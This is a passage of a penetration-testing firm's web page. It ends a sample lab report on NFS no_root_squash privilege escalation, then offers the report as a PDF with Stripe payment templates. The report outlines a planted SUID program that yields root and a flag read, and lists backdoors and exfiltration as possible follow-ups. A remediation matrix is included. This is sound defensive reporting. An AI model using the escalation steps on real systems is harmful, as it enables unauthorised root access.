+    • /home/ubuntu/sharedfolder
+
+[3] Exploitation
+    ↓
+    Mounted /tmp from the attack machine
+    Placed a small program there, owned by root with the SUID bit set
+    no_root_squash kept root as the owner (Finding #1)
+
+[4] Privilege Escalation
+    ↓
+    Ran the program from karen's session: ./nfs
+    Result: root@ip-10-80-158-255
+
+[5] Post-Exploitation Activities
+    ↓
+    • Retrieved flag: cat /home/matt/flag7.txt → <span class="cover"><span class="hidden-text">covered</span><i class="c4"></i></span>
+    • Potential actions: Install backdoors, exfiltrate data, pivot to other systems</pre>
+<div>
+<h3 class="r-h2">Recommendations Priority Matrix</h3>
+<div aria-label="Table" class="r-wide" role="group" tabindex="0"><table>
+<thead><tr><th>Priority</th><th>Action</th><th>Timeline</th><th>Effort</th></tr></thead>
+<tbody>
+<tr><td>P1</td><td>Turn root_squash back on for every export</td><td class="r-n">Immediate (0-24 hours)</td><td>Low</td></tr>
+<tr><td>P1</td><td>Replace the wildcard (*) with named hosts, and stop sharing /tmp and the backup folder</td><td class="r-n">Immediate (0-24 hours)</td><td>Low</td></tr>
+<tr><td>P1</td><td>Allow the NFS ports only from trusted networks</td><td class="r-n">Immediate (0-24 hours)</td><td>Medium</td></tr>
+<tr><td>P1</td><td>Check for planted SUID programs and signs of earlier use</td><td class="r-n">Short-term (1-7 days)</td><td>Medium</td></tr>
+<tr><td>P2</td><td>Move shares to one dedicated folder on a filesystem mounted with nosuid</td><td class="r-n">Medium-term (1-4 weeks)</td><td>Medium</td></tr>
+<tr><td>P2</td><td>Use read-only exports, and Kerberos for sensitive data</td><td class="r-n">Medium-term (1-4 weeks)</td><td>High</td></tr>
+<tr><td>P3</td><td>Review all shares and backups on a schedule, with a test restore</td><td class="r-n">Long-term (1-3 months)</td><td>Medium</td></tr>
+</tbody>
+</table></div>
+</div>
+<p class="r-signoff"><b>Tom Griffin, R3Security</b> · Assessment date: January 19, 2026 · Write-up completed December 30, 2026</p>
+</section>
+        </div>
+        <div class="buy-go">
+          <p class="actions"><a class="btn btn-ink" href="/contact.html?about=Shared%20folder%20report" data-window="buy-shared-folder">Ask me for the PDF</a></p>
+          <p>Reading it here is free. <span data-offer hidden>Sign up for a penetration test within 30 days of buying, and the <span data-price></span> comes off its price.</span><span data-later hidden>The PDF is not for sale yet.</span></p>
+        </div>
+        <p><a href="/reports.html">All six sample reports</a></p>
+      </div>
+    </section>
+    <div class="band more">
+      <div class="wrap">
+        <section class="window slim buy" id="buy-shared-folder" data-report="Shared folder">
+          <h2>The PDF: Shared folder</h2>
+          <p>It says what the weak spots are, what they could mean for a business, and what to fix first. A report about your own systems would look like this.</p>
+          <p>A PDF, 13 pages. It is the report you can read here for free, as a file to keep and print. Passwords, keys and lab answers are covered in it too.</p>
+          <div class="buy-place"><p>To get it, <a href="/contact.html?about=Shared%20folder%20report" target="_blank" rel="noopener">write to me</a>.</p></div>
+        </section>
+      </div>
+    </div>
+  </main>
+  <!-- part: foot -->
+  <footer class="site-footer">
+    <div class="wrap">
+      <div class="cols">
+        <div>
+          <p><a class="logo" href="/"><svg viewBox="0 0 64 64" aria-hidden="true" focusable="false"><path class="logo-walls" d="M14 5V36M14 52V59M32 5V10M32 26V59M50 5V34M50 50V59"/><path class="logo-way" d="M1 44H23V18H41V42H63"/></svg>R3Security</a></p>
+          <p class="muted">Penetration testing for small business. R3Security LLC is a Michigan company, run by me, Tom Griffin.</p>
+        </div>
+        <nav aria-label="Pages">
+          <h2>Pages</h2>
+          <ul>
+            <li><a href="/reports.html">Sample reports</a></li>
+            <li><a href="/test.html">How a test goes</a></li>
+            <li><a href="/blog/">Blog</a></li>
+            <li><a href="/about.html">About</a></li>
+            <li><a href="/careers.html">Careers</a></li>
+          </ul>
+        </nav>
+        <nav aria-label="Get in touch">
+          <h2>Get in touch</h2>
+          <ul>
+            <li><a href="/request.html">Ask about a test</a></li>
+            <li><a href="/updates.html">Get updates by email</a></li>
+            <li><a href="/contact.html">Contact</a></li>
+            <li><a href="https://tomgriffin.netlify.app" target="_blank" rel="noopener">Tom&rsquo;s portfolio</a></li>
+            <li><a href="https://www.youtube.com/@R3Secur1ty" target="_blank" rel="noopener">YouTube</a></li>
+          </ul>
+        </nav>
+      </div>
+      <p class="legal small muted">&copy; 2026 R3Security LLC. All rights reserved.<span class="dot"> &middot; </span><a href="/privacy.html">Privacy</a> &middot; <a href="/terms.html">Terms</a></p>
+    </div>
+  </footer>
+  <!-- /part: foot -->
+  <!-- part: buy -->
+  <!-- The pay form. js/pay.js puts it in the window of the report that is bought. -->
+  <template id="pay-form">
+    <div class="buy-form">
+      <p class="buy-price"><b data-price></b> <span>One payment. The file is yours to keep.</span></p>
+      <p>Sign up for a penetration test within 30 days of buying, and the <span data-price></span> comes off its price.</p>
+      <form novalidate>
+        <div class="field">
+          <label for="buy-email">Your email</label>
+          <span class="hint" id="buy-email-hint">Stripe sends the receipt here.</span>
+          <input type="email" id="buy-email" autocomplete="email" maxlength="254" aria-describedby="buy-email-hint">
+        </div>
+        <p class="buy-where"><b>United States only for now.</b> Your card&rsquo;s billing address must be there.</p>
+        <div class="buy-card"></div>
+        <p class="buy-say" role="alert"></p>
+        <p class="actions"><button class="btn btn-ink" type="submit"></button></p>
+        <p class="small muted">Stripe takes the payment. Your card number goes to Stripe and never to me. <a href="/privacy.html#buying" target="_blank" rel="noopener">What Stripe gets, and what I keep</a>. <a href="/terms.html#buying" target="_blank" rel="noopener">Buying a report</a>.</p>
+      </form>
+    </div>
+  </template>
+  <template id="pay-done">
+    <div class="buy-done">
+      <h3 tabindex="-1">Paid. Thank you.</h3>
+      <p data-offer>Sign up for a penetration test by <b data-until></b>, and the <span data-price></span> comes off its price. <a href="/request.html" target="_blank" rel="noopener">Ask about a test</a></p>
+      <p class="actions"><button class="btn btn-ink" type="button">Download the PDF</button></p>
+      <p class="buy-say" role="alert"></p>
+      <p class="small muted">Save the file now: this button is here until you close this tab. Lost it later? <a href="/contact.html" target="_blank" rel="noopener">Write to me</a> from the email address on the receipt, and I send it again.</p>
+    </div>
+  </template>
+  <!-- /part: buy -->
+  <!-- part: mark -->
+  <template data-window-mark><svg class="depth" viewBox="0 0 44 44" aria-hidden="true" focusable="false"><path class="floor" d="M22 27l15 5-15 5-15-5z"/><path class="way way-3" d="M13 19v13l6 1"/><path class="shop" d="M19 27h8v6h-8z"/><path class="floor" d="M22 16l16 5-16 5-16-5z"/><path class="way way-2" d="M30 10v11l-17-1"/><path class="floor" d="M22 4l18 6-18 6-18-6z"/><path class="way" d="M44 8l-14 2"/></svg></template>
+  <!-- /part: mark -->
+</body>
+</html>
